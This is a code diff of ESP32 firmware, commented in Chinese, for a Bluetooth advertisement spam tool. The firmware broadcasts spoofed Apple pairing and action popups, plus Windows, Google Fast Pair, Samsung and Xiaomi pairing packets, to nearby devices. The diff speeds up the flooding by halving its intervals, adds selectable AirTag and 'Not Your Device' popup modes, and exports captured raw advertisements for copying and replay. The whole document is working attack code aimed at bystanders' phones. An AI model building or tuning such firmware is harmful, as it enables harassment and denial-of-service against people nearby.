@@ -47,8 +47,8 @@ bool     g_learnMode = false;
 uint8_t  g_learnBuf[31];
 uint8_t  g_learnLen = 0;
 
-uint16_t g_advMs = 90;          // 每次广播停留时间
-uint16_t g_gapMs = 15;          // 两次之间的空档
+uint16_t g_advMs = 45;          // 每次广播停留时间
+uint16_t g_gapMs = 5;           // 两次之间的空档
 uint32_t g_spamSent = 0;
 uint32_t g_genIdx = 0;
 
@@ -97,6 +97,13 @@ const AppleDev APPLE_DEVS[] = {
   {"Powerbeats Fit",            0x2F20},
 };
 const int APPLE_DEV_N = sizeof(APPLE_DEVS) / sizeof(APPLE_DEVS[0]);
+
+// AirTag / Hermes 不属于"耳机音箱"，纯耳机模式下排除，避免弹出一堆追踪器提示
+bool isTagId(uint16_t id) { return id == 0x0055 || id == 0x0030; }
+
+// 耳机模式只放音频设备；Not Your Device 变体只在"全部"模式里出现
+bool g_ppAudioOnly = true;
+bool g_ppNotYour   = false;
 
 // NearbyAction 动作码（Apple Action 弹窗）
 const uint8_t NA_ACTIONS[] = {0x13, 0x24, 0x05, 0x27, 0x20, 0x19, 0x1E,
@@ -218,8 +225,13 @@ void onAdvResult(const uint8_t* bda, int rssi, uint8_t addrType,
 // Apple ProximityPair（配对弹窗），31 字节，格式来自 Flipper / Bruce：
 //   1E FF 4C 00 | 07 19 | prefix | idH idL | 55 | 随机3 | 00 00 | 随机16
 void buildApplePP() {
-  const AppleDev& d = APPLE_DEVS[esp_random() % APPLE_DEV_N];
-  const uint8_t prefix = (esp_random() % 8 == 0) ? 0x01 : 0x07;   // 偶尔来一发"不是你的设备"
+  int idx = 0;
+  for (int t = 0; t < 12; t++) {
+    idx = (int)(esp_random() % APPLE_DEV_N);
+    if (!g_ppAudioOnly || !isTagId(APPLE_DEVS[idx].id)) break;
+  }
+  const AppleDev& d = APPLE_DEVS[idx];
+  const uint8_t prefix = (g_ppNotYour && (esp_random() % 8 == 0)) ? 0x01 : 0x07;
   uint8_t* b = g_advBuf;
   uint8_t i = 0;
   b[i++] = 0x1E; b[i++] = 0xFF; b[i++] = 0x4C; b[i++] = 0x00;
@@ -519,7 +531,14 @@ String devicesJson() {
     s += ",\"t\":" + String(g_dev[i].tracker ? 1 : 0);
     s += ",\"seen\":" + String(g_dev[i].seen);
     s += ",\"ms\":" + String(g_dev[i].lastMs);
-    s += "}";
+    // 原始广播十六进制：抓不到型号时，可以把自己 iPhone 开的"隔空投送/热点"广播抄下来
+    s += ",\"hex\":\"";
+    for (uint8_t k = 0; k < g_dev[i].advLen; k++) {
+      char h[3];
+      snprintf(h, sizeof(h), "%02x", g_dev[i].adv[k]);
+      s += h;
+    }
+    s += "\"}";
   }
   s += "]";
   return s;
@@ -539,20 +558,35 @@ void spamStart(const String& set, uint16_t advMs, uint16_t gapMs) {
   if (base == "win") base = "windows";
   if (base == "mi")  base = "xiaomi";
 
+  // 耳机配对（干净）默认；apple-all 才带 AirTag；apple-action 是电视那类动作弹窗
+  g_ppAudioOnly = true;
+  g_ppNotYour   = false;
+  bool wantPP = false, wantNA = false;
+  if (allSets || base == "apple" || base == "apple-audio") {
+    wantPP = true;
+  } else if (base == "apple-all") {
+    wantPP = true;
+    g_ppAudioOnly = false;
+    g_ppNotYour = true;
+  } else if (base == "apple-action" || base == "apple-tv" || base == "tv") {
+    wantNA = true;
+  }
+
   g_pool.clear();
   auto add = [&](int g) { g_pool.push_back(g); };
-  if (allSets || base == "apple")   { add(G_APPLE_PP); add(G_APPLE_NA); }
+  if (wantPP)  add(G_APPLE_PP);
+  if (wantNA)  add(G_APPLE_NA);
   if (allSets || base == "windows") { add(G_WIN); }
   if (allSets || base == "google")  { add(G_FASTPAIR); }
   if (allSets || base == "samsung") { add(G_SAM_WATCH); add(G_SAM_BUDS); }
   if (allSets || base == "xiaomi")  { add(G_MI); }
   if (g_pool.empty()) { for (int g = 0; g < G_N; g++) add(g); }
 
-  g_advMs = advMs ? advMs : 90;
-  g_gapMs = gapMs ? gapMs : 15;
+  g_advMs = advMs ? advMs : 45;
+  g_gapMs = gapMs ? gapMs : 5;
   if (g_advMs < 20)  g_advMs = 20;
   if (g_advMs > 400) g_advMs = 400;
-  if (g_gapMs < 5)   g_gapMs = 5;
+  if (g_gapMs < 3)   g_gapMs = 3;
 
   g_spamSent = 0;
   g_genIdx   = 0;
@@ -596,8 +630,8 @@ bool spamLearn(int idx, uint16_t advMs, uint16_t gapMs) {
 
   g_learnMode = true;
   g_custom    = false;
-  g_advMs = advMs ? advMs : 90;
-  g_gapMs = gapMs ? gapMs : 15;
+  g_advMs = advMs ? advMs : 45;
+  g_gapMs = gapMs ? gapMs : 5;
   g_spamSent = 0;
   g_rateCount = 0;
   g_rateWinStart = millis();
